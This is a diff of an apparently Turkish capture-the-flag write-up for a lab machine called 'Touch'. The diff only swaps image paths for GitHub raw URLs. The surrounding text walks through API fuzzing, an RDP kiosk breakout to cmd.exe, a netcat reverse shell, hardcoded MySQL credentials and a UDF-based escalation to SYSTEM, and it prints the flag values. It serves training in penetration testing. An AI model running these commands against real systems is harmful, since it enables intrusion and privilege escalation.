@@ -4,7 +4,7 @@ date: "2026-11-30"
 tags: ["Windows", "Kiosk Mode Bypass", "RDP", "MySQL UDF", "Privilege Escalation"]
 excerpt: "Nexion DeviceHub kiosk panelindeki seri numarası doğrulamasının fuzzing ile atlatılması, RDP ile bağlanılan kiosk uygulamasındaki bir hatayla cmd.exe erişimi elde edilmesi ve MySQL root hesabı üzerinden UDF DLL enjeksiyonuyla SYSTEM yetkisine ulaşılması."
 read: "15 dk"
-cover: "/img/nmap.png"
+cover: "https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/nmap.png"
 ---
 
 Touch makinesi, bir "Nexion DeviceHub" kiosk cihazının web paneli üzerinden başlıyor. Panel sadece şifre istiyor, kaynak kodundaki bir ipucu şifrenin cihaz seri numarası olduğunu söylüyor. API endpoint'i fuzzing ile bulunan seri numarasıyla panele giriş yapılıyor, panelden RDP credential'ları ele geçiriliyor. RDP ile bağlanılan kiosk uygulaması bir "sınırlı mod" (kiosk mode) ile çalışıyor; bu uygulama kapatma/yeniden tarama akışındaki bir hata ile `cmd.exe`'ye erişim sağlanıyor. Buradan user flag okunuyor, bir reverse shell alınıyor, dosya sisteminde bulunan bir kaynak kod dosyasından MySQL credential'ları ele geçiriliyor ve MySQL root hesabı üzerinden bir UDF (User Defined Function) DLL'i enjekte edilerek `NT AUTHORITY\SYSTEM` yetkisiyle root flag okunuyor.
@@ -17,7 +17,7 @@ Touch makinesi, bir "Nexion DeviceHub" kiosk cihazının web paneli üzerinden b
 nmap -sC -sV -p- -min-rate 5000 -T4 10.129.158.248 -oN nmap.txt
 ```
 
-<img width="769" height="446" alt="nmap" src="/img/nmap.png" />
+<img width="769" height="446" alt="nmap" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/nmap.png" />
 
 
 Klasik Windows portları (135 - RPC, 3389 - RDP) yanında, 8443 portunda özel bir web uygulaması (Nexion DeviceHub) çalışıyor. İlk giriş noktası burası olacak, çünkü RDP'ye zaten geçerli bir credential olmadan bağlanamayız.
@@ -46,7 +46,7 @@ Panelin altında gizli endpoint'ler olup olmadığını anlamak için dizin fuzz
 ffuf -u http://10.129.158.248:8443/FUZZ -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt -fw 1
 ```
 
-<img width="941" height="517" alt="ffuf1" src="/img/ffuf1.png" />
+<img width="941" height="517" alt="ffuf1" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/ffuf1.png" />
 
 Bu tarama `/api` dizinini ortaya çıkardı. Aynı mantıkla bir seviye daha derine indim:
 
@@ -54,11 +54,11 @@ Bu tarama `/api` dizinini ortaya çıkardı. Aynı mantıkla bir seviye daha der
 ffuf -u http://10.129.158.248:8443/api/FUZZ -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt -fw 1
 ```
 
-<img width="973" height="502" alt="ffuf2" src="/img/ffuf2.png" />
+<img width="973" height="502" alt="ffuf2" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/ffuf2.png" />
 
 `/api/status` endpoint'i 200 döndü. İçeriği:
 
-<img width="559" height="226" alt="apistatus" src="/img/apistatus.png" />
+<img width="559" height="226" alt="apistatus" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/apistatus.png" />
 
 Bu endpoint kimlik doğrulama gerektirmeden cihaz bilgilerini (ve kritik olarak seri numarasını) sızdırıyor. Bu klasik bir **information disclosure / broken access control** zafiyeti - hassas bir alan (seri numarası = şifre) yetkisiz erişime açık bırakılmış.
 
@@ -68,7 +68,7 @@ Bu endpoint kimlik doğrulama gerektirmeden cihaz bilgilerini (ve kritik olarak 
 
 ## 4. Dashboard - RDP Credential Keşfi
 
-<img width="974" height="791" alt="dashboard" src="/img/dashboard.png" />
+<img width="974" height="791" alt="dashboard" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/dashboard.png" />
 
 Panel içine girdikten sonra Dashboard sekmesinde "Show" butonuna bastığımda gizlenmiş bir credential seti ortaya çıktı:
 
@@ -88,32 +88,32 @@ Bulduğum credential'larla RDP bağlantısı kurdum:
 ```bash
 xfreerdp /v:10.129.158.248 /u:KioskUser /sec:rdp /cert:ignore
 ```
-<img width="1176" height="367" alt="rdp" src="/img/rdp.png" />
+<img width="1176" height="367" alt="rdp" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/rdp.png" />
 
 Bağlantı kurulduğunda karşıma doğrudan bir **kiosk uygulaması** çıktı (masaüstüne değil, kısıtlı bir uygulamaya düşüyorum). Uygulama bir "staff girişi" ekranı sunuyor, dil seçimi yaptırıyor ve ardından panelden aldığım credential'ları giriş olarak istiyor.
 
-<img width="1276" height="828" alt="staff1" src="/img/staff1.png" />
+<img width="1276" height="828" alt="staff1" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/staff1.png" />
 
-<img width="1278" height="795" alt="staff2" src="/img/staff2.png" />
+<img width="1278" height="795" alt="staff2" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/staff2.png" />
 
-<img width="1275" height="832" alt="staff3" src="/img/staff3.png" />
+<img width="1275" height="832" alt="staff3" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/staff3.png" />
 
 Giriş yaptıktan sonra Dashboard'da işlem loglarının düştüğünü gördüm; uygulama bir pasaport/belge tarama adımına geçiyor (muhtemelen bir donanım tarayıcıyı simüle ediyor).
 
 **Bypass mantığı:** Tarama adımı tam olarak başlarken dashboard üzerinden "poweroff" (tarayıcıyı kapat) komutunu tetikledim. Tarayıcı kapalıyken tekrar tarama başlattığımda, uygulama beklenen donanım yanıtını alamadığı için bir **hata ekranına** düşüyor ve bu hata ekranı bana bir link sunuyor. Bu, klasik bir **error-state / race condition** zafiyeti: uygulama, beklenmedik bir donanım hatasını güvenli şekilde ele almıyor ve kısıtlı kiosk modundan çıkan bir pencere açıyor.
 
-<img width="961" height="792" alt="poweroff" src="/img/poweroff.png" />
+<img width="961" height="792" alt="poweroff" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/poweroff.png" />
 
-<img width="1274" height="773" alt="error" src="/img/error.png" />
+<img width="1274" height="773" alt="error" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/error.png" />
 
-<img width="1277" height="799" alt="link" src="/img/link.png" />
+<img width="1277" height="799" alt="link" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/link.png" />
 
 Açılan hata linkinin adres çubuğuna şunu yazdım:
 
 ```
 C://Windows//System32//Cmd.exe
 ```
-<img width="1276" height="325" alt="cmdindi" src="/img/cmdindi.png" />
+<img width="1276" height="325" alt="cmdindi" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/cmdindi.png" />
 
 Uygulama bunu bir dosya indirme isteği gibi işleyip `cmd.exe`'yi indirmeme izin verdi. İndirdiğim `cmd.exe`'yi çalıştırdığımda, kiosk modunun dışında, tam yetkili (KioskUser bağlamında) bir komut istemi elde ettim.
 
@@ -125,7 +125,7 @@ Kiosk tarayıcısı/uygulaması, kullanıcı girdisini (adres çubuğu) yeterinc
 
 `cmd.exe` üzerinden masaüstüne giderek user flag'i okudum:
 
-<img width="849" height="281" alt="usertxt" src="/img/usertxt.png" />
+<img width="849" height="281" alt="usertxt" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/usertxt.png" />
 
 ---
 
@@ -140,7 +140,7 @@ Elimdeki cmd.exe erişimi kararsız olduğu için (kiosk uygulaması arka planda
 python3 -m http.server 8000
 ```
 
-<img width="1132" height="326" alt="serveraçtık" src="/img/serveraçtık.png" />
+<img width="1132" height="326" alt="serveraçtık" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/servera%C3%A7t%C4%B1k.png" />
 
 
 **Hedefte - nc.exe'yi indirip (certutil ile, native bir Windows LOLBin kullanarak) doğrudan reverse shell olarak tetikledim:**
@@ -156,7 +156,7 @@ rlwrap nc -nvlp 1234
 
 Bağlantı geldi ve stabil bir shell elde ettim:
 
-<img width="527" height="345" alt="shellaldık" src="/img/shellaldık.png" />
+<img width="527" height="345" alt="shellaldık" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/shellald%C4%B1k.png" />
 
 
 ## 8. Post-Exploitation - Kaynak Kod İncelemesi
@@ -175,9 +175,9 @@ type index.ts
 
 ve şu satırı buldum:
 
-<img width="1030" height="298" alt="database" src="/img/database.png" />
+<img width="1030" height="298" alt="database" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/database.png" />
 
-<img width="957" height="579" alt="mysqlvar" src="/img/mysqlvar.png" />
+<img width="957" height="579" alt="mysqlvar" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/mysqlvar.png" />
 
 
 Bu, uygulamanın veritabanı bağlantı bilgilerini (**hardcoded credentials**) içeren klasik bir güvenlik hatası. Kaynak kodun dosya sisteminde düz metin olarak erişilebilir bırakılması, local bir saldırgana veritabanına doğrudan erişim imkânı veriyor.
@@ -196,7 +196,7 @@ MySQL client'ı `C:\MySQL\bin` dizininde buldum ve bulduğum credential ile bağ
 mysql.exe -u kiosk_app -pK!0sk_R3pl1ca#DB -h 127.0.0.1 -P 3306 -e "SHOW DATABASES;"
 ```
 
-<img width="776" height="129" alt="mysql1" src="/img/mysql1.png" />
+<img width="776" height="129" alt="mysql1" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/mysql1.png" />
 
 
 `htb_airways` veritabanı ilgi çekici, tablolarına baktım:
@@ -351,7 +351,7 @@ sys_eval('type C:\\Users\\Administrator\\Desktop\\root.txt')
 37ecb57e8e7aa2efa0a599ea0dc6e90f
 ```
 
-<img width="1088" height="97" alt="roottxt" src="/img/roottxt.png" />
+<img width="1088" height="97" alt="roottxt" src="https://raw.githubusercontent.com/burakcanbalta/burakcanbalta.github.io/main/public/img/roottxt.png" />
 
 
 **User Flag:** `96c15b11cf2291c3488c7217bea75b37`
